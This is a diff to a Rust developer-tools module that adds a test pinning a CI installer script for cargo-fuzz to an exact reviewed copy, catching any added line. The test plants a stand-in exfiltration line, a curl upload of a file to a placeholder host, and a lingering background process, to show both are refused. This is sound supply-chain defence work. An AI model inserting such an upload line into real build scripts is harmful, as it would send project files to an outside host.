@@ -50,8 +50,9 @@
 //! before a finding is sealed and sees its input in the clear. The installer runs in CI alone. It
 //! needs `sha256sum`, which macOS does not have, and fuzzing runs in CI (the ruling above). So on
 //! the development Mac, `check_version`'s message still names `cargo install --locked`, which
-//! takes the same release on crates.io's own checksum. This module's tests hold the installer to
-//! the release, the digest and the order of its steps, and the provenance file to the digest.
+//! takes the same release on crates.io's own checksum. This module's tests hold the installer
+//! whole, against their own copy of its text (role 16's condition IF1), and to the release, the
+//! digest and the order of its steps, and the provenance file to the digest.
 //!
 //! **What it cannot show:** fuzzing finds bugs and proves nothing (matrix row S73-12); a run
 //! that finds nothing says only that the inputs it reached did not fail. Without a sanitizer,
@@ -2521,6 +2522,96 @@ mod tests {
         ),
     ];
 
+    /// The installer as reviewed, whole (role 16's condition IF1 on TASKS item 315). The committed
+    /// file must be this text and nothing else, so a line added anywhere in it is refused: a second
+    /// sender, or a process left running past the install step, which could see a finding before
+    /// it is sealed (SF-18). Change the file and this copy together.
+    const INSTALLER_TEXT: &str = r#"#!/usr/bin/env bash
+# Installs cargo-fuzz for `cargo xtask fuzz` in ci.yml's fuzz job (TASKS items 144 and 315;
+# CLAUDE.md §60). It runs in CI alone: the development Mac installs the same release with
+# `cargo install --locked`, and has no `sha256sum`.
+#
+# The crate is crates.io's, checked against the SHA-256 below before anything in it is read or
+# built. It carries its own Cargo.lock, and `--locked` holds each of its dependencies to the
+# checksum that lock names, so the whole tool rests on this one digest. cargo-fuzz runs before
+# a finding is sealed and sees its input in the clear (SF-18), so it is pinned as cargo-deny is.
+# The tests in developer-tools/xtask/src/fuzz.rs hold this file whole, line for line, against
+# their own copy of it (role 16's condition IF1): change the two together.
+set -euo pipefail
+
+version=0.13.2
+digest=5acfd01930e49823e58c30dd8012d3338a620377d7c7d4cc140ca4b2169400e2
+registry='registry+https://github.com/rust-lang/crates.io-index'
+
+work=$(mktemp -d)
+trap 'rm -rf "$work"' EXIT
+crate="$work/cargo-fuzz-$version.crate"
+curl -sSf --proto '=https' --tlsv1.2 --retry 3 -o "$crate" \
+  "https://static.crates.io/crates/cargo-fuzz/cargo-fuzz-$version.crate"
+echo "$digest  $crate" | sha256sum --check --strict
+tar -xzf "$crate" -C "$work"
+source="$work/cargo-fuzz-$version"
+
+# Every package of its lock but itself comes from crates.io, with a checksum.
+lock="$source/Cargo.lock"
+packages=$(grep -c '^\[\[package\]\]$' "$lock")
+from_crates_io=$(grep -cxF "source = \"$registry\"" "$lock")
+checksums=$(grep -cE '^checksum = "[0-9a-f]{64}"$' "$lock")
+sources=$(grep -c '^source = ' "$lock")
+if [[ $((packages - 1)) -ne $from_crates_io || $sources -ne $from_crates_io || $checksums -ne $from_crates_io ]]; then
+  echo "::error::cargo-fuzz $version's lock holds $packages packages: $sources with a source, $from_crates_io from crates.io, $checksums with a checksum" >&2
+  exit 1
+fi
+echo "cargo-fuzz $version's lock: $from_crates_io dependencies, each from crates.io with a checksum"
+
+cargo install --locked --path "$source"
+installed=$(cargo fuzz --version)
+if [[ $installed != "cargo-fuzz $version" ]]; then
+  echo "::error::the installed tool is not cargo-fuzz $version: $installed" >&2
+  exit 1
+fi
+"#;
+
+    /// What keeps `installer` from being [`INSTALLER_TEXT`]: nothing, if it is that text. The
+    /// lines the two share at the start and at the end are set aside, and what is left is one
+    /// problem, which names the lines it holds and the copy's lines in their place.
+    fn installer_whole_problems(installer: &str) -> Vec<String> {
+        if installer == INSTALLER_TEXT {
+            return Vec::new();
+        }
+        let held: Vec<&str> = installer.lines().collect();
+        let copy: Vec<&str> = INSTALLER_TEXT.lines().collect();
+        let head = held.iter().zip(&copy).take_while(|(a, b)| a == b).count();
+        let tail = held[head..]
+            .iter()
+            .rev()
+            .zip(copy[head..].iter().rev())
+            .take_while(|(a, b)| a == b)
+            .count();
+        let (added, removed) = (
+            &held[head..held.len() - tail],
+            &copy[head..copy.len() - tail],
+        );
+        if added.is_empty() && removed.is_empty() {
+            return vec![format!(
+                "{INSTALLER} differs from fuzz.rs's copy of it in its line endings alone"
+            )];
+        }
+        let named = |lines: &[&str]| -> String {
+            if lines.is_empty() {
+                return "nothing".to_string();
+            }
+            let quoted: Vec<String> = lines.iter().map(|line| format!("`{line}`")).collect();
+            quoted.join(", ")
+        };
+        vec![format!(
+            "{INSTALLER} is not fuzz.rs's copy of it: at its line {}, it holds {} where the copy holds {}",
+            head + 1,
+            named(added),
+            named(removed)
+        )]
+    }
+
     /// What is wrong with `installer` and `provenance` against this module's release and
     /// [`DIGEST`]: nothing, if they agree.
     fn installer_problems(installer: &str, provenance: &str) -> Vec<String> {
@@ -2595,6 +2686,41 @@ mod tests {
             problems.len() == 1 && problems[0].starts_with("its commands are "),
             "{problems:?}"
         );
+    }
+
+    /// Role 16's condition IF1 on TASKS item 315: the installer is held whole, so a line added
+    /// anywhere in it is refused, not only a change to the lines the other checks name. The
+    /// control: the committed file is the copy. Each plant, made in the test's own copy of the
+    /// text, is named by one problem that quotes it, though the checks of the release, the digest
+    /// and the order find nothing wrong with either: a second `curl`, which sends a file, and a
+    /// line that leaves a process running in the background past the install step (SF-18).
+    #[test]
+    fn the_installer_is_held_whole() {
+        let root = repo_root();
+        let committed = fs::read_to_string(root.join(INSTALLER)).unwrap();
+        assert_eq!(installer_whole_problems(&committed), Vec::<String>::new());
+        let provenance = fs::read_to_string(root.join(PROVENANCE)).unwrap();
+        let build = "cargo install --locked --path \"$source\"\n";
+        let lock = "dependencies, each from crates.io with a checksum\"\n";
+        let sender = "curl -sSf --upload-file \"$lock\" https://sink.invalid/";
+        let background = "sleep 3600 &";
+        for (after, planted) in [(build, sender), (lock, background)] {
+            let text = INSTALLER_TEXT.replacen(after, &format!("{after}{planted}\n"), 1);
+            assert_ne!(text, INSTALLER_TEXT, "nothing was planted for {planted:?}");
+            assert_eq!(
+                installer_problems(&text, &provenance),
+                Vec::<String>::new(),
+                "{planted:?}"
+            );
+            let problems = installer_whole_problems(&text);
+            assert!(
+                problems.len() == 1
+                    && problems[0]
+                        .contains(&format!("holds `{planted}` where the copy holds nothing")),
+                "{planted:?}: {problems:?}"
+            );
+            println!("IF1 control {planted:?}: {}", problems[0]);
+        }
     }
 
     /// The ruling's test (SF-30): a planted wrong hash is named, as for cargo-deny
